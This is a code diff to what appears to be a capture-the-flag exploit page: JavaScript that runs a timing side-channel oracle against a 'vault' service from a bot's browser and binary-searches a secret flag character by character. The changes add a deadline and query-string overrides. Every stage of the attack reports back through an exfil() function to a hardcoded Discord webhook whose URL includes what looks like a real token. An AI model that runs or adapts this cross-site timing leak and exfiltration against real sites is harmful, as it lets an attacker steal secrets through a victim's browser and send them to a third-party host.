@@ -34,8 +34,18 @@
 // when the challenge instance's port rotates.
 const VAULT_BASE = new URLSearchParams(location.search).get("base") || "http://vault.test:8890";
 const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1544729205252685844/6nJJOEUsW2jMcSyFwFtBC5VSWXUzTX4SfpcReJrSM6oXlLDxAXMdf5aNihO_ozRv2cbf";
-const TRIALS_PER_QUERY = 5;     // samples per oracle call, median is used
+// overridable via ?trials=N and ?deadline_ms=N for quick testing without
+// editing/republishing this file
+const TRIALS_PER_QUERY = Number(new URLSearchParams(location.search).get("trials")) || 3;
 const MAX_FLAG_LEN = 80;
+// HARD wall-clock budget. If the vault is still sealed, the oracle has
+// nothing real to distinguish and will just chase noise through all
+// MAX_FLAG_LEN iterations - that alone can run past bot.js's 15-minute
+// BOT_TIMEOUT and leave the bot "busy" for everyone. This deadline forces
+// document.title = "DONE" well before that, no matter what state we're in.
+const DEADLINE_MS = Number(new URLSearchParams(location.search).get("deadline_ms")) || 60000;
+const startTime = performance.now();
+function timeLeft() { return DEADLINE_MS - (performance.now() - startTime); }
 const CHARSET_LOW = 0x20, CHARSET_HIGH = 0x7e; // printable ASCII range to search
 const PAD = "\uffff".repeat(8); // forces "greater than" comparisons to resolve on our char
 
@@ -156,6 +166,7 @@ async function findNextChar(known, threshold) {
   // invariant: oracle(known + chr(lo) + PAD) is true (or lo is the floor),
   //            oracle(known + chr(hi) + PAD) is false (or hi is flag[i])
   while (lo < hi) {
+    if (timeLeft() <= 0) break; // deadline hit mid-character, bail with best guess
     const mid = Math.ceil((lo + hi) / 2);
     const guess = known + String.fromCharCode(mid) + PAD;
     const isGreater = await oracle(guess, threshold); // flag > known+chr(mid)+PAD? effectively flag[i] > mid
@@ -166,14 +177,23 @@ async function findNextChar(known, threshold) {
 
 async function run() {
   document.title = "running";
-  await exfil("", `starting against VAULT_BASE=${VAULT_BASE}`);
+  await exfil("", `starting against VAULT_BASE=${VAULT_BASE} deadline_ms=${DEADLINE_MS} trials=${TRIALS_PER_QUERY}`);
   const cal = await calibrate();
-  if (Math.abs(cal.trueTiming - cal.falseTiming) < 2) {
-    await exfil("", "WARNING: calibration timings too close, oracle unreliable on this network path");
+  const separation = Math.abs(cal.trueTiming - cal.falseTiming);
+  if (separation < 2) {
+    await exfil(
+      "",
+      `WARNING: calibration separation only ${separation.toFixed(2)}ms (true=${cal.trueTiming.toFixed(2)} false=${cal.falseTiming.toFixed(2)}) - ` +
+      `likely means the vault is still SEALED (no real true/false difference to measure), or the oracle just isn't viable over this network path.`
+    );
   }
 
   let known = "";
   for (let i = 0; i < MAX_FLAG_LEN; i++) {
+    if (timeLeft() <= 0) {
+      await exfil(known, `DEADLINE HIT after ${i} chars - stopping here, bot is now free`);
+      break;
+    }
     const code = await findNextChar(known, cal.threshold);
     const ch = String.fromCharCode(code);
     known += ch;
